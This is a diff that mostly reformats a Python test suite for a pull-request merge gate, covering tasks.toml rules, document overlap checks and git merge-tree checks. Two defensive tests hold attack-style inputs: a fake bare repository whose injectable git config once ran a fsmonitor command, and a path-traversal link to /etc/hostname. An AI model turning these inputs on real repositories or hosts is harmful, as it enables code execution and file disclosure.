@@ -2775,8 +3163,9 @@ class TasksTomlRaceTests(unittest.TestCase):
     def test_waiting_is_not_for_a_tasks_toml_refusal(self):
         api = self.api([file_entry(TASKS)])
         wait = FakeWait(api)
-        code, text = go_batch(api, flags=("--wait", "--approval", str(CID)), sleep=wait.sleep, clock=wait.clock,
-                              docs_merge=self.docs_merge(["docs/tasks.toml conflicts"]))
+        code, text = go_batch(
+            api, flags=("--wait", "--approval", str(CID)), sleep=wait.sleep, clock=wait.clock, docs_merge=self.docs_merge(["docs/tasks.toml conflicts"])
+        )
         self.assertEqual((code, wait.sleeps, api.merged), (1, [], []), text)
 
 
@@ -2786,8 +3175,10 @@ class TasksTomlMergeGitTests(unittest.TestCase):
     ENV, git, write, commit_all = MergeTreeGitTests.ENV, MergeTreeGitTests.git, MergeTreeGitTests.write, MergeTreeGitTests.commit_all
 
     def row(self, tid, deps=(), title="t"):
-        return (f'[[task]]\nid = "{tid}"\ntitle = "{title}"\nmilestone = "M0"\nstatus = "todo"\nassignee = "implementer"\nrisk_class = "B"\nrisk = "normal"\n'
-                f'depends_on = [{", ".join(chr(34) + d + chr(34) for d in deps)}]\n\n')
+        return (
+            f'[[task]]\nid = "{tid}"\ntitle = "{title}"\nmilestone = "M0"\nstatus = "todo"\nassignee = "implementer"\nrisk_class = "B"\nrisk = "normal"\n'
+            f"depends_on = [{', '.join(chr(34) + d + chr(34) for d in deps)}]\n\n"
+        )
 
     HEAD = 'milestones = ["M0"]\n\n[[milestone]]\nid = "M0"\ntitle = "T"\npurpose = "P."\n\n'
 
@@ -2943,8 +3334,18 @@ class DocumentOverlapTests(unittest.TestCase):
                 self.refused(self.shared(PLAN_MD, TASKS, other), r"main changed since this PR's base " + MB[:7], re.escape(other), called=False)
 
     def test_what_is_not_on_the_list_is_not_a_document(self):
-        for name in ("docs/plan.md", "docs/PLAN.md.bak", "docs/Tasks.toml", "docs/TESTING.md", "docs/milestones/M2.md", "docs/product/stories.md",
-                     "REVIEW.md", "README.md", "handoff/m2-x.md", "scripts/docs_check_allowlist.txt"):
+        for name in (
+            "docs/plan.md",
+            "docs/PLAN.md.bak",
+            "docs/Tasks.toml",
+            "docs/TESTING.md",
+            "docs/milestones/M2.md",
+            "docs/product/stories.md",
+            "REVIEW.md",
+            "README.md",
+            "handoff/m2-x.md",
+            "scripts/docs_check_allowlist.txt",
+        ):
             with self.subTest(name=name):
                 self.refused(self.shared(name), r"main changed since this PR's base " + MB[:7], re.escape(name), called=False)
 
@@ -2953,17 +3354,30 @@ class DocumentOverlapTests(unittest.TestCase):
             for side in ("main", "pr"):
                 odd, plain = [file_entry(PLAN_MD, **kw)], [file_entry(PLAN_MD)]
                 with self.subTest(kw=kw, side=side):
-                    self.refused(self.api(odd if side == "main" else plain, odd if side == "pr" else plain), r"main changed since this PR's base",
-                                 r"docs/PLAN\.md", called=False)
+                    self.refused(
+                        self.api(odd if side == "main" else plain, odd if side == "pr" else plain),
+                        r"main changed since this PR's base",
+                        r"docs/PLAN\.md",
+                        called=False,
+                    )
 
     def test_a_failing_document_check_refuses_with_every_reason(self):
-        text = self.refused(self.shared(PLAN_MD), r"broken link", r"second reason", r"merge main into the PR and let CI run",
-                            result=["docs/PLAN.md merged with main: broken link", "second reason"])
+        text = self.refused(
+            self.shared(PLAN_MD),
+            r"broken link",
+            r"second reason",
+            r"merge main into the PR and let CI run",
+            result=["docs/PLAN.md merged with main: broken link", "second reason"],
+        )
         self.assertEqual(text.count("merge main into the PR and let CI run"), 2)
 
     def test_an_unreadable_document_check_refuses(self):
-        self.refused(self.shared(PLAN_MD, TASKS), r"cannot check the merge of docs/PLAN\.md, docs/tasks\.toml with main.*timed out",
-                     r"merge main into the PR and let CI run", result=merge_ready.MergeCheckError("timed out"))
+        self.refused(
+            self.shared(PLAN_MD, TASKS),
+            r"cannot check the merge of docs/PLAN\.md, docs/tasks\.toml with main.*timed out",
+            r"merge main into the PR and let CI run",
+            result=merge_ready.MergeCheckError("timed out"),
+        )
 
     def test_an_unreadable_tip_of_main_refuses_shared_documents(self):
         api = self.shared(PLAN_MD, tip=None)
@@ -2975,8 +3389,12 @@ class DocumentMergeGitTests(unittest.TestCase):
     """M2-205 with real git and the real check scripts on the merge of the PR head with main's tip."""
 
     ENV, git, write, commit_all = MergeTreeGitTests.ENV, MergeTreeGitTests.git, MergeTreeGitTests.write, MergeTreeGitTests.commit_all
-    setUp, row, HEAD, publish_pair = (TasksTomlMergeGitTests.setUp, TasksTomlMergeGitTests.row, TasksTomlMergeGitTests.HEAD,
-                                      TasksTomlMergeGitTests.publish_pair)
+    setUp, row, HEAD, publish_pair = (
+        TasksTomlMergeGitTests.setUp,
+        TasksTomlMergeGitTests.row,
+        TasksTomlMergeGitTests.HEAD,
+        TasksTomlMergeGitTests.publish_pair,
+    )
 
     def side(self, name, files):
         """A commit on a new branch off the base that writes these files (None deletes)."""
@@ -3037,8 +3455,12 @@ class DocumentMergeGitTests(unittest.TestCase):
 
     def looks_like_a_repository(self, config=""):
         """Top-level files that make git take a directory without .git for a bare repository and obey its config."""
-        return {"HEAD": "ref: refs/heads/main\n", "objects/x": "x\n", "refs/x": "x\n",
-                "config": f"[core]\n\trepositoryformatversion = 0\n\tbare = false\n\tworktree = .\n{config}"}
+        return {
+            "HEAD": "ref: refs/heads/main\n",
+            "objects/x": "x\n",
+            "refs/x": "x\n",
+            "config": f"[core]\n\trepositoryformatversion = 0\n\tbare = false\n\tworktree = .\n{config}",
+        }
 
     def test_a_tree_that_looks_like_a_repository_runs_nothing(self):  # self-review: a fsmonitor command in the PR's `config` ran
         marker, _ = self.marker()
@@ -3056,8 +3478,9 @@ class DocumentMergeGitTests(unittest.TestCase):
         outside = self.work.parent / "outside.md"
         outside.write_text("x\n", encoding="utf-8")
         link = os.path.join("..", "..", "..", "..", "..", "..", "..", "etc", "hostname")
-        self.assertRegex("\n".join(self.problems(*self.pair({PLAN_MD: PLAN.replace("first", f"[x]({link})")}, {PLAN_MD: self.BOTTOM}))),
-                         r"docs_check\.py.*broken-link")
+        self.assertRegex(
+            "\n".join(self.problems(*self.pair({PLAN_MD: PLAN.replace("first", f"[x]({link})")}, {PLAN_MD: self.BOTTOM}))), r"docs_check\.py.*broken-link"
+        )
 
     def test_code_in_the_merged_tree_is_never_imported(self):
         marker = self.work.parent / "ran"
@@ -3093,6 +3516,7 @@ class DocumentMergeGitTests(unittest.TestCase):
         tree = self.publish_pair(head, tip)
         real = subprocess.run
         for name, error in (("tasks.py", OSError("no python")), ("docs_check.py", subprocess.TimeoutExpired("x", 1)), ("trace_check.py", OSError("x"))):
+
             def run_(args, name=name, error=error, **kw):
                 if any(str(a).endswith(name) for a in args) and args[0] != "git":
                     raise error
@@ -3162,13 +3586,15 @@ class TasksSyncContentTests(unittest.TestCase):
         self.refused(self.api(TASKS_BASE.replace('title = "B"\nstatus = "todo"', 'title = "B"\nstatus = "done"')), r"M1-O1 is an owner task")
 
     def test_changes_beyond_status_and_pr_are_refused(self):
-        cases = {"title": TASKS_BASE.replace('title = "A"', 'title = "A2"'),
-                 "depends_on": TASKS_BASE.replace("depends_on = []", 'depends_on = ["M1-O1"]', 1),
-                 "task added": TASKS_BASE + '\n[[task]]\nid = "M1-03"\n',
-                 "comment edit": TASKS_BASE.replace("priority.", "nothing."),
-                 "todo to dropped": TASKS_BASE.replace('title = "A"\nstatus = "todo"', 'title = "A"\nstatus = "dropped"'),
-                 "done to todo": TASKS_BASE.replace('title = "C"\nstatus = "done"', 'title = "C"\nstatus = "todo"'),
-                 "not toml": "this is = = not toml"}
+        cases = {
+            "title": TASKS_BASE.replace('title = "A"', 'title = "A2"'),
+            "depends_on": TASKS_BASE.replace("depends_on = []", 'depends_on = ["M1-O1"]', 1),
+            "task added": TASKS_BASE + '\n[[task]]\nid = "M1-03"\n',
+            "comment edit": TASKS_BASE.replace("priority.", "nothing."),
+            "todo to dropped": TASKS_BASE.replace('title = "A"\nstatus = "todo"', 'title = "A"\nstatus = "dropped"'),
+            "done to todo": TASKS_BASE.replace('title = "C"\nstatus = "done"', 'title = "C"\nstatus = "todo"'),
+            "not toml": "this is = = not toml",
+        }
         for name, new in cases.items():
             with self.subTest(name):
                 self.refused(self.api(new))
@@ -3297,7 +3723,7 @@ class WiringTests(unittest.TestCase):
         doc = self.read("docs/ORCHESTRATION.md")
         self.assertRegex(doc, r"(?s)Screenshot goldens \(`app/src/test/screenshots/\*\*`\) are owner-only on purpose.*owner-batch")
         self.assertNotIn("Screenshot goldens and new gate tests are follow-ups", doc)
-        golden = doc[doc.index("Screenshot goldens (`app/src/test/screenshots/**`) are owner-only on purpose"):]
+        golden = doc[doc.index("Screenshot goldens (`app/src/test/screenshots/**`) are owner-only on purpose") :]
         golden = golden[: golden.index("\n")]  # R1-02: both routes of §1.1 are named, the low-risk record (7680868799) and the approver (7243276183)
         self.assertRegex(golden, r"7680868799")
         self.assertRegex(golden, r"approve_facts\.py --low-risk")
@@ -3333,17 +3759,21 @@ class WiringTests(unittest.TestCase):
         self.assertRegex(doc, r"hand-resolved conflict")
         self.assertNotRegex(doc, r"same patch")
 
-    R6_ALLOWLIST = (r"kind `general` is fail-closed \(owner decision, #15 comment 7058755858, replacing ruling 1 of #15 comment 7019683156\): only kotlin "
-                    r"sources and tests under `app/src/` and `core/<module>/src/`, app resources and docs files that are not owner-only may merge as "
-                    r"`general`; every other path, including config, dotfiles, build scripts, workflows, `firebase/` and `scripts/`, is owner-only by default")
+    R6_ALLOWLIST = (
+        r"kind `general` is fail-closed \(owner decision, #15 comment 7058755858, replacing ruling 1 of #15 comment 7019683156\): only kotlin "
+        r"sources and tests under `app/src/` and `core/<module>/src/`, app resources and docs files that are not owner-only may merge as "
+        r"`general`; every other path, including config, dotfiles, build scripts, workflows, `firebase/` and `scripts/`, is owner-only by default"
+    )
 
-    R7_RISK = (r"also owner-only for `general`: kotlin outside `dk/bjarkebjarke/tally/`, a `testing/` package under it "
-               r"outside `core/testing`, kotest `projectconfig` and "
-               r"`packageconfig` classes, every `lint\.xml` and `lint-baseline\.xml`, `res/xml/` and its qualified forms such as `res/xml-v31/`, "
-               r"a values alias of an xml resource, and `docs/collaborating\.md`\. `docs/tasks\.toml` merges as `general` only when the diff "
-               r"changes nothing but the `status` and `pr` lines of agent tasks and a status changes only from todo to done "
-               r"\(owner decision, #15 comments 7059534826 and 7062026912\)\. "
-               r"residual risk: a path list cannot stop every test-weakening change inside source directories, so the pr reviewer stays the main defence")
+    R7_RISK = (
+        r"also owner-only for `general`: kotlin outside `dk/bjarkebjarke/tally/`, a `testing/` package under it "
+        r"outside `core/testing`, kotest `projectconfig` and "
+        r"`packageconfig` classes, every `lint\.xml` and `lint-baseline\.xml`, `res/xml/` and its qualified forms such as `res/xml-v31/`, "
+        r"a values alias of an xml resource, and `docs/collaborating\.md`\. `docs/tasks\.toml` merges as `general` only when the diff "
+        r"changes nothing but the `status` and `pr` lines of agent tasks and a status changes only from todo to done "
+        r"\(owner decision, #15 comments 7059534826 and 7062026912\)\. "
+        r"residual risk: a path list cannot stop every test-weakening change inside source directories, so the pr reviewer stays the main defence"
+    )
 
     def test_docs_record_the_r7_rules_and_the_residual_risk(self):
         doc = re.sub(r"\s+", " ", self.read("docs/ORCHESTRATION.md")).lower()
@@ -3363,8 +3793,9 @@ class WiringTests(unittest.TestCase):
 
     def test_docs_say_an_approval_may_sit_on_the_current_or_the_previous_state_issue(self):  # M1-78
         doc = re.sub(r"\s+", " ", self.read("docs/ORCHESTRATION.md"))
-        self.assertIn("it must be the owner's account, on the current or the previous state issue (found by the label "
-                      "`orchestrator-state`, §3.4) and unedited", doc)
+        self.assertIn(
+            "it must be the owner's account, on the current or the previous state issue (found by the label `orchestrator-state`, §3.4) and unedited", doc
+        )
         for rel in ("docs/ORCHESTRATION.md", "docs/DECISIONS.md", "agents/prompts/orchestrator.md"):
             with self.subTest(rel=rel):  # M2-138.1: the pointer and its PR are gone
                 self.assertNotRegex(self.read(rel), r"STATE_ISSUE|pointer[ -]PR|(rotation|state issue) pointer|move the pointer")
@@ -3410,8 +3841,10 @@ class RepositoryTests(unittest.TestCase):
             code, text = go(api, repo=None)
         resolve.assert_called_once_with(owner="bondo")
         self.assertEqual((code, [m[0] for m in api.merged]), (0, [f"repos/{REPO}/pulls/{N}/merge"]), text)
-        with mock.patch.object(repo_slug, "resolve", return_value="bondo/renamed-repo"), \
-                mock.patch.object(merge_ready, "evaluate", return_value=({}, ["stop here"])) as evaluate:
+        with (
+            mock.patch.object(repo_slug, "resolve", return_value="bondo/renamed-repo"),
+            mock.patch.object(merge_ready, "evaluate", return_value=({}, ["stop here"])) as evaluate,
+        ):
             code, text = go(make_api(), repo=None)
         self.assertEqual((code, evaluate.call_args.args[1]), (1, "bondo/renamed-repo"), text)
 
